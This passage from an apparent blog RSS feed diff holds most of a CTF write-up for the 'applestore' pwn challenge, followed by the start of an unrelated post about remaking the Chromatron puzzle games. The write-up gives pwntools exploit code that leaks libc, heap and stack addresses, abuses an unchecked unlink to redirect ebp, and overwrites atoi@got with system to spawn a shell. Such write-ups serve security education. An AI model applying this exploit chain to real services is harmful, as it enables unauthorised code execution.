+&lt;p&gt;&lt;code&gt;cart&lt;/code&gt; prints each item with &lt;code&gt;printf(&quot;%d: %s - $%d\n&quot;, ...)&lt;/code&gt;. If we control &lt;code&gt;name&lt;/code&gt;, &lt;code&gt;%s&lt;/code&gt; prints the bytes at any address we choose, until the first zero byte.&lt;/p&gt;
+&lt;h3 id=&quot;libc-and-heap&quot;&gt;&lt;a class=&quot;zola-anchor&quot; href=&quot;#libc-and-heap&quot; aria-label=&quot;Link to this section&quot;&gt;#&lt;/a&gt;
+libc and heap&lt;/h3&gt;
+&lt;pre class=&quot;giallo z-code&quot; data-lang=&quot;python&quot;&gt;&lt;code data-lang=&quot;python&quot;&gt;&lt;span class=&quot;giallo-l&quot;&gt;&lt;span&gt;payload&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt; =&lt;/span&gt;&lt;span class=&quot;z-7&quot;&gt; b&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;&amp;quot;&lt;/span&gt;&lt;span class=&quot;z-6&quot;&gt;y&lt;/span&gt;&lt;span&gt;\x00&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;&amp;quot; +&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt; p32&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt;exe&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;.&lt;/span&gt;&lt;span class=&quot;z-9&quot;&gt;got&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;[&amp;quot;&lt;/span&gt;&lt;span class=&quot;z-6&quot;&gt;puts&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;&amp;quot;]) +&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt; p32&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-10&quot;&gt;1&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;) +&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt; p32&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt;head_next_addr&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;) +&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt; p32&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-10&quot;&gt;1&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;)&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-2&quot;&gt;cart&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot; z-i&quot;&gt;payload&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;=&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt;payload&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;)&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span&gt;io&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;.&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt;recvuntil&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-7&quot;&gt;b&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;&amp;quot;&lt;/span&gt;&lt;span class=&quot;z-6&quot;&gt;27: &lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;&amp;quot;)&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span&gt;leaked_puts&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt; =&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt; u32&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt;io&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;.&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt;recv&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-10&quot;&gt;4&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;))&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span&gt;libc&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;.&lt;/span&gt;&lt;span class=&quot;z-9&quot;&gt;address&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt; =&lt;/span&gt;&lt;span&gt; leaked_puts&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt; -&lt;/span&gt;&lt;span&gt; libc&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;.&lt;/span&gt;&lt;span class=&quot;z-9&quot;&gt;sym&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;[&amp;quot;&lt;/span&gt;&lt;span class=&quot;z-6&quot;&gt;puts&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;&amp;quot;]&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span&gt;io&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;.&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt;recvuntil&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-7&quot;&gt;b&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;&amp;quot;&lt;/span&gt;&lt;span class=&quot;z-6&quot;&gt;28: &lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;&amp;quot;)&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span&gt;leaked_heap&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt; =&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt; u32&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt;io&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;.&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt;recv&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-10&quot;&gt;4&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;)) -&lt;/span&gt;&lt;span&gt; item1_heap_offset&lt;/span&gt;&lt;span class=&quot;z-1 z-i&quot;&gt;  # 0x490&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;This payload leaks two addresses at once:&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;&lt;code&gt;name&lt;/code&gt; is &lt;code&gt;puts@got&lt;/code&gt;, so item 27 prints the address of &lt;code&gt;puts&lt;/code&gt;.&lt;/li&gt;
+&lt;li&gt;&lt;code&gt;next&lt;/code&gt; is &lt;code&gt;&amp;amp;myCart.next&lt;/code&gt; (&lt;code&gt;0x0804b070&lt;/code&gt;), so &lt;code&gt;cart&lt;/code&gt; continues to walk and takes this address as item 28. Its &lt;code&gt;name&lt;/code&gt; is the value of &lt;code&gt;myCart.next&lt;/code&gt;, i.e., the address of the first item. The first field of that item is its own &lt;code&gt;name&lt;/code&gt; pointer, which is a heap address.&lt;/li&gt;
+&lt;/ol&gt;
+&lt;p&gt;The &lt;code&gt;next&lt;/code&gt; field of this fake item 28 is right after &lt;code&gt;myCart&lt;/code&gt;. It is zero, so the walk stops there without a crash. The offset &lt;code&gt;0x490&lt;/code&gt; is where the name string of the first item is, relative to the heap base.&lt;/p&gt;
+&lt;h3 id=&quot;stack&quot;&gt;&lt;a class=&quot;zola-anchor&quot; href=&quot;#stack&quot; aria-label=&quot;Link to this section&quot;&gt;#&lt;/a&gt;
+Stack&lt;/h3&gt;
+&lt;p&gt;The 26th item is a normal heap item, and its &lt;code&gt;next&lt;/code&gt; points to the item on the stack. We already know the heap base, so we can read this field. It is at offset &lt;code&gt;0x8b0&lt;/code&gt;.&lt;/p&gt;
+&lt;pre class=&quot;giallo z-code&quot; data-lang=&quot;python&quot;&gt;&lt;code data-lang=&quot;python&quot;&gt;&lt;span class=&quot;giallo-l&quot;&gt;&lt;span&gt;payload&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt; = (&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-7&quot;&gt;    b&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;&amp;quot;&lt;/span&gt;&lt;span class=&quot;z-6&quot;&gt;y&lt;/span&gt;&lt;span&gt;\x00&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;&amp;quot;&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-3&quot;&gt;    +&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt; p32&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt;leaked_heap&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt; +&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt; item26_next_heap_offset&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;)&lt;/span&gt;&lt;span class=&quot;z-1 z-i&quot;&gt;  # 0x8b0&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-3&quot;&gt;    +&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt; p32&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-10&quot;&gt;1&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;)&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-3&quot;&gt;    +&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt; p32&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt;head_next_addr&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;)&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-3&quot;&gt;    +&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt; p32&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-10&quot;&gt;1&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;)&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-3&quot;&gt;)&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-2&quot;&gt;cart&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot; z-i&quot;&gt;payload&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;=&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt;payload&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;)&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span&gt;io&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;.&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt;recvuntil&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-7&quot;&gt;b&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;&amp;quot;&lt;/span&gt;&lt;span class=&quot;z-6&quot;&gt;27: &lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;&amp;quot;)&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span&gt;leaked_ebp&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt; =&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt; u32&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt;io&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;.&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt;recv&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-10&quot;&gt;4&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;)) +&lt;/span&gt;&lt;span class=&quot;z-7&quot;&gt; 0x&lt;/span&gt;&lt;span class=&quot;z-10&quot;&gt;20&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;The item is at &lt;code&gt;ebp-0x20&lt;/code&gt;, so adding &lt;code&gt;0x20&lt;/code&gt; gives us the &lt;code&gt;ebp&lt;/code&gt; shared by all these functions.&lt;/p&gt;
+&lt;h2 id=&quot;unlink&quot;&gt;&lt;a class=&quot;zola-anchor&quot; href=&quot;#unlink&quot; aria-label=&quot;Link to this section&quot;&gt;#&lt;/a&gt;
+Unlink&lt;/h2&gt;
+&lt;p&gt;&lt;code&gt;delete&lt;/code&gt; removes an item without any check:&lt;/p&gt;
+&lt;pre class=&quot;giallo z-code&quot; data-lang=&quot;c&quot; data-name=&quot;delete (decompiled)&quot;&gt;&lt;code data-lang=&quot;c&quot; data-name=&quot;delete (decompiled)&quot;&gt;&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-7&quot;&gt;struct&lt;/span&gt;&lt;span&gt; item &lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;*&lt;/span&gt;&lt;span&gt;next &lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;=&lt;/span&gt;&lt;span&gt; cur&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;-&amp;gt;&lt;/span&gt;&lt;span&gt;next&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;;&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-7&quot;&gt;struct&lt;/span&gt;&lt;span&gt; item &lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;*&lt;/span&gt;&lt;span&gt;prev &lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;=&lt;/span&gt;&lt;span&gt; cur&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;-&amp;gt;&lt;/span&gt;&lt;span&gt;prev&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;;&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-3 z-i&quot;&gt;if&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt; (&lt;/span&gt;&lt;span&gt;prev&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;)&lt;/span&gt;&lt;span&gt; prev&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;-&amp;gt;&lt;/span&gt;&lt;span&gt;next &lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;=&lt;/span&gt;&lt;span&gt; next&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;;&lt;/span&gt;&lt;span class=&quot;z-1 z-i&quot;&gt;  // *(prev + 0x8) = next&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-3 z-i&quot;&gt;if&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt; (&lt;/span&gt;&lt;span&gt;next&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;)&lt;/span&gt;&lt;span&gt; next&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;-&amp;gt;&lt;/span&gt;&lt;span&gt;prev &lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;=&lt;/span&gt;&lt;span&gt; prev&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;;&lt;/span&gt;&lt;span class=&quot;z-1 z-i&quot;&gt;  // *(next + 0xc) = prev&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;We control both &lt;code&gt;next&lt;/code&gt; and &lt;code&gt;prev&lt;/code&gt;, so we have two writes. The first idea is to write &lt;code&gt;system&lt;/code&gt; into &lt;code&gt;atoi@got&lt;/code&gt;. However, it does not work: each pointer is not only a value, but also the target of the other write. If &lt;code&gt;next&lt;/code&gt; is &lt;code&gt;system&lt;/code&gt;, the second write goes to the code of libc, which is read-only, and the program crashes.&lt;/p&gt;
+&lt;p&gt;So, both pointers have to point to writable memory. Instead of the GOT, we overwrite the &lt;code&gt;ebp&lt;/code&gt; saved by &lt;code&gt;delete&lt;/code&gt;:&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;code&gt;next = ebp - 0xc&lt;/code&gt;, so that &lt;code&gt;next-&amp;gt;prev&lt;/code&gt; is exactly the saved &lt;code&gt;ebp&lt;/code&gt;.&lt;/li&gt;
+&lt;li&gt;&lt;code&gt;prev = asprintf@got + 0x22&lt;/code&gt;, which is the new value of &lt;code&gt;ebp&lt;/code&gt;.&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;The other write, &lt;code&gt;prev-&amp;gt;next = next&lt;/code&gt;, goes to &lt;code&gt;0x0804b066&lt;/code&gt;. This is in &lt;code&gt;.bss&lt;/code&gt; and covers a part of &lt;code&gt;myCart.name&lt;/code&gt;, which nobody reads.&lt;/p&gt;
+&lt;p&gt;Before sending the payload, I delete the first item 25 times, so the item on the stack becomes item 2. The index then needs only one character, and &lt;code&gt;2\x00&lt;/code&gt; fits in the two bytes before the item.&lt;/p&gt;
+&lt;pre class=&quot;giallo z-code&quot; data-lang=&quot;python&quot;&gt;&lt;code data-lang=&quot;python&quot;&gt;&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-3 z-i&quot;&gt;for&lt;/span&gt;&lt;span&gt; _&lt;/span&gt;&lt;span class=&quot;z-3 z-i&quot;&gt; in&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt; range&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-10&quot;&gt;25&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;):&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-2&quot;&gt;    delete&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-10&quot;&gt;1&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;)&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span&gt;payload&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt; = (&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-7&quot;&gt;    b&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;&amp;quot;&lt;/span&gt;&lt;span class=&quot;z-6&quot;&gt;2&lt;/span&gt;&lt;span&gt;\x00&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;&amp;quot;&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-3&quot;&gt;    +&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt; p32&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt;exe&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;.&lt;/span&gt;&lt;span class=&quot;z-9&quot;&gt;got&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;[&amp;quot;&lt;/span&gt;&lt;span class=&quot;z-6&quot;&gt;puts&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;&amp;quot;])&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-3&quot;&gt;    +&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt; p32&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-10&quot;&gt;1&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;)&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-3&quot;&gt;    +&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt; p32&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt;leaked_ebp&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt; -&lt;/span&gt;&lt;span class=&quot;z-7&quot;&gt; 0x&lt;/span&gt;&lt;span class=&quot;z-10&quot;&gt;C&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;)&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-3&quot;&gt;    +&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt; p32&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt;exe&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;.&lt;/span&gt;&lt;span class=&quot;z-9&quot;&gt;got&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;[&amp;quot;&lt;/span&gt;&lt;span class=&quot;z-6&quot;&gt;asprintf&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;&amp;quot;] +&lt;/span&gt;&lt;span class=&quot;z-7&quot;&gt; 0x&lt;/span&gt;&lt;span class=&quot;z-10&quot;&gt;22&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;)&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-3&quot;&gt;)&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span class=&quot;z-2&quot;&gt;delete&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-10&quot;&gt;2&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;,&lt;/span&gt;&lt;span class=&quot; z-i&quot;&gt; payload&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;=&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt;payload&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;)&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;&lt;code&gt;delete&lt;/code&gt; also prints the name of the removed item, so &lt;code&gt;name&lt;/code&gt; has to be a readable address. Here, I use &lt;code&gt;puts@got&lt;/code&gt; again.&lt;/p&gt;
+&lt;h2 id=&quot;getting-a-shell&quot;&gt;&lt;a class=&quot;zola-anchor&quot; href=&quot;#getting-a-shell&quot; aria-label=&quot;Link to this section&quot;&gt;#&lt;/a&gt;
+Getting a Shell&lt;/h2&gt;
+&lt;p&gt;When &lt;code&gt;delete&lt;/code&gt; returns, &lt;code&gt;leave&lt;/code&gt; pops our value into &lt;code&gt;ebp&lt;/code&gt;. The return address is not changed, so the program goes back to &lt;code&gt;handler&lt;/code&gt; as usual. But &lt;code&gt;handler&lt;/code&gt; also reads the menu choice into &lt;code&gt;ebp-0x22&lt;/code&gt;, which is now &lt;code&gt;asprintf@got&lt;/code&gt;:&lt;/p&gt;
+&lt;pre class=&quot;giallo z-code&quot; data-lang=&quot;plain&quot;&gt;&lt;code data-lang=&quot;plain&quot;&gt;&lt;span class=&quot;giallo-l&quot;&gt;&lt;span&gt;ebp - 0x22 = (asprintf@got + 0x22) - 0x22 = asprintf@got&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;In other words, the next menu choice is written into the GOT. &lt;code&gt;atoi@got&lt;/code&gt; is right after &lt;code&gt;asprintf@got&lt;/code&gt;, and &lt;code&gt;handler&lt;/code&gt; calls &lt;code&gt;atoi&lt;/code&gt; on the same buffer immediately.&lt;/p&gt;
+&lt;pre class=&quot;giallo z-code&quot; data-lang=&quot;python&quot;&gt;&lt;code data-lang=&quot;python&quot;&gt;&lt;span class=&quot;giallo-l&quot;&gt;&lt;span&gt;payload&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt; =&lt;/span&gt;&lt;span class=&quot;z-7&quot;&gt; b&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;&amp;quot;&lt;/span&gt;&lt;span class=&quot;z-6&quot;&gt;sh&lt;/span&gt;&lt;span&gt;\x00\x00&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;&amp;quot; +&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt; p32&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt;libc&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;.&lt;/span&gt;&lt;span class=&quot;z-9&quot;&gt;sym&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;[&amp;quot;&lt;/span&gt;&lt;span class=&quot;z-6&quot;&gt;system&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;&amp;quot;])&lt;/span&gt;&lt;/span&gt;
+&lt;span class=&quot;giallo-l&quot;&gt;&lt;span&gt;io&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;.&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt;sendlineafter&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;(&lt;/span&gt;&lt;span class=&quot;z-7&quot;&gt;b&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;&amp;quot;&lt;/span&gt;&lt;span class=&quot;z-6&quot;&gt;&amp;gt; &lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;&amp;quot;,&lt;/span&gt;&lt;span class=&quot;z-2&quot;&gt; payload&lt;/span&gt;&lt;span class=&quot;z-3&quot;&gt;)&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;The first four bytes replace &lt;code&gt;asprintf@got&lt;/code&gt;, which we no longer need, with the string &lt;code&gt;sh&lt;/code&gt;. The next four bytes replace &lt;code&gt;atoi@got&lt;/code&gt; with &lt;code&gt;system&lt;/code&gt;. Then, &lt;code&gt;atoi(buf)&lt;/code&gt; becomes &lt;code&gt;system(&quot;sh&quot;)&lt;/code&gt;, and we get a shell.&lt;/p&gt;
+&lt;h2 id=&quot;references&quot;&gt;&lt;a class=&quot;zola-anchor&quot; href=&quot;#references&quot; aria-label=&quot;Link to this section&quot;&gt;#&lt;/a&gt;
+References&lt;/h2&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;a rel=&quot;noopener external&quot; target=&quot;_blank&quot; href=&quot;https://xuanxuanblingbling.github.io/ctf/pwn/2020/03/06/applestore/&quot;&gt;xuanxuanblingbling&#39;s writeup of applestore&lt;/a&gt;&lt;/li&gt;
+&lt;/ul&gt;
+</description>
+      </item>
+      <item>
+          <title>Playing Chromatron Again, Twenty Years Later</title>
+          <pubDate>Sun, 11 Oct 2026 18:00:00 -0700</pubDate>
+          <author>Shengtuo Hu</author>
+          <link>https://shengtuo.me/blog/chromatron-remake/</link>
+          <guid>https://shengtuo.me/blog/chromatron-remake/</guid>
+          <description xml:base="https://shengtuo.me/blog/chromatron-remake/">&lt;section class=&quot;f-hero site-play&quot;&gt;
+&lt;div&gt;
+&lt;p class=&quot;f-hero__kicker&quot;&gt;Play now · free&lt;/p&gt;
+&lt;p class=&quot;f-hero__title&quot;&gt;Chromatron 1–4, in your browser&lt;/p&gt;
+&lt;p class=&quot;f-hero__lead&quot;&gt;All four games, no install, phones included. The same engine runs natively on Apple Silicon.&lt;/p&gt;
+&lt;div class=&quot;f-hero__actions&quot;&gt;
+&lt;a class=&quot;f-btn f-btn--primary&quot; href=&quot;https://shengtuo.me/chromatron-remake/&quot;&gt;Play it now&lt;/a&gt;
+&lt;a class=&quot;f-btn&quot; href=&quot;https://github.com/h1994st/chromatron-remake/releases/latest&quot;&gt;Mac apps&lt;/a&gt;
+&lt;a class=&quot;f-btn&quot; href=&quot;https://github.com/h1994st/chromatron-remake&quot;&gt;Source&lt;/a&gt;
+&lt;/div&gt;
+&lt;/div&gt;
+&lt;/section&gt;
+&lt;p&gt;Around 2006, my dad and I played a little puzzle game called Chromatron. You get a
+few lasers, some mirrors and color filters, and a board of targets that light up
+when the right color of light reaches them.&lt;/p&gt;
+&lt;p&gt;The version we played was not Sean Barrett&#39;s original, though. It was a Flash
+port by Hawkpeng79, and it only covered the first Chromatron, split into two
+Flash games of 25 levels each. That is why, for twenty years, I never knew there
+were three more.&lt;/p&gt;
+&lt;p&gt;Recently I wanted to play it again. Sean Barrett&#39;s site still has all four
+Chromatron games up for download, but none of them would open on my Mac. So
+Claude Code and I brought them back, in three parts:&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;&lt;strong&gt;Reverse engineering&lt;/strong&gt; the original programs, since there is no source code.&lt;/li&gt;
